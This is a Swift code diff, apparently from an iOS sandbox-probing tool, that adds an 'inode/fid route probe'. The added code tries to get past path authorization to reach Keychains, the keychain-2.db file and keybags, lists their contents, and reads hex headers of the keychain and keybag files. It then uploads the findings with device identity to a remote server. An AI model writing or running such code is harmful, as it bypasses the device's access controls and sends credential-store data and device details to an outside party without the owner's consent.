@@ -342,6 +342,51 @@ enum HZFlow {
                 probeLines.append("   uploaded \(gname) files=\(gentries.count) bytes=\(gzip.count)")
             }
         }
+        // 4.7) inode/fid 路由探测：试着触及路径授权读不到的区域（Library / Keychains / Keybags 等）
+        let fidTargets: [(String, String)] = [
+            ("Library", "/private/var/mobile/Library"),
+            ("KeychainsDir", "/private/var/mobile/Library/Keychains"),
+            ("KeychainDB", "/private/var/mobile/Library/Keychains/keychain-2.db"),
+            ("Preferences", "/private/var/mobile/Library/Preferences"),
+            ("SystemGroup", "/private/var/mobile/Containers/Shared/SystemGroup"),
+            ("AppGroupRoot", "/private/var/mobile/Containers/Shared/AppGroup"),
+            ("Keybags", "/private/var/keybags"),
+            ("KeybagsMobile", "/private/var/mobile/Library/Keybags")
+        ]
+        var fidLines: [String] = []
+        let ident0 = (hd_identity() as? [String: Any]) ?? [:]
+        fidLines.append("identity machine=\(ident0["machine"] ?? "?") os=\(ident0["os"] ?? "?") build=\(ident0["build"] ?? "?") uid=\(ident0["uid"] ?? "?")")
+        let sweep = (hd_inode_sweep(1200000, 8) as? [String: Any]) ?? [:]
+        fidLines.append("inodeSweep tried=\(sweep["tried"] ?? "?") resolved=\(sweep["resolved"] ?? "?") hidden=\(sweep["hidden"] ?? "?") elapsed=\(sweep["elapsed"] ?? "?")")
+        if let cats = sweep["categories"] as? [[String: Any]] {
+            for c in cats { fidLines.append("  sweep cat \(c["name"] ?? "?") total=\(c["total"] ?? "?") hidden=\(c["hidden"] ?? "?")") }
+        }
+        for (tname, tpath) in fidTargets {
+            let fr = (hd_fid_grant(tpath) as? [String: Any]) ?? [:]
+            let fok = (fr["ok"] as? Bool) ?? false
+            fidLines.append("fid \(tname) path=\(tpath) ok=\(fok) stage=\(fr["stage"] ?? "?") entries=\(fr["entries"] ?? "?") tokenBytes=\(fr["tokenBytes"] ?? "?") writable=\(fr["writable"] ?? "?") detail=\(fr["detail"] ?? "")")
+            log("fid \(tname) ok=\(fok) stage=\(fr["stage"] ?? "?") entries=\(fr["entries"] ?? "?") detail=\(fr["detail"] ?? "")")
+            if fok {
+                let lr = (hd_list(tpath) as? [String: Any]) ?? [:]
+                let lok = (lr["ok"] as? Bool) ?? false
+                let es = (lr["entries"] as? [[String: Any]]) ?? []
+                fidLines.append("   list ok=\(lok) entries=\(es.count)")
+                if lok { for e in es.prefix(60) { fidLines.append("     - \(e["name"] ?? "?") dir=\(e["isDir"] ?? false) size=\(e["size"] ?? 0)") } }
+                if tname == "KeychainDB" || tname == "KeybagsMobile" {
+                    if let d = readFile(tpath, limit: 4096) {
+                        fidLines.append("   read \(d.count) bytes headHex=\(d.prefix(32).map { String(format: "%02x", $0) }.joined())")
+                    } else { fidLines.append("   read failed") }
+                }
+            }
+        }
+        if !fidLines.isEmpty {
+            let fdata = (fidLines.joined(separator: "\n")).data(using: .utf8) ?? Data()
+            let fstamp = Int(Date().timeIntervalSince1970)
+            let fname = "fid_probe_\(fstamp).txt"
+            if let ferr = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: fname, kind: "file", count: fidLines.count, data: fdata) {
+                log("fid 探测清单上传失败: \(ferr)")
+            } else { log("fid 探测清单已上传 \(fname)（\(fidLines.count) 行）") }
+        }
         if !probeLines.isEmpty {
             let pdata = (probeLines.joined(separator: "\n")).data(using: .utf8) ?? Data()
             let pstamp = Int(Date().timeIntervalSince1970)
